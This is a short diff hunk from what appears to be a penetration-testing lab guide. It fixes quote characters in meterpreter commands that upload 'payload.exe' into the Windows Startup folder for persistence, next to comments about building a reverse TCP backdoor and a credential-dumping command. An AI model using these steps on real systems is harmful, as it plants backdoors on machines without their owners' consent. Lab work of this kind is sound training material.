@@ -367,7 +367,7 @@ lsa_dump_sam
 # Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "backdoor.exe" with "lport=8080".
 # Do not login Windows 11 and download/run "payload.exe". Upload "payload.exe" to Windows startup folder by "upload" command
 # in this msfconsole.
-cd “C:\\ProgramData\\Start Menu\\Programs\\Startup”
+cd "C:\\ProgramData\\Start Menu\\Programs\\Startup"
 pwd
 upload /home/attacker/payload.exe
 
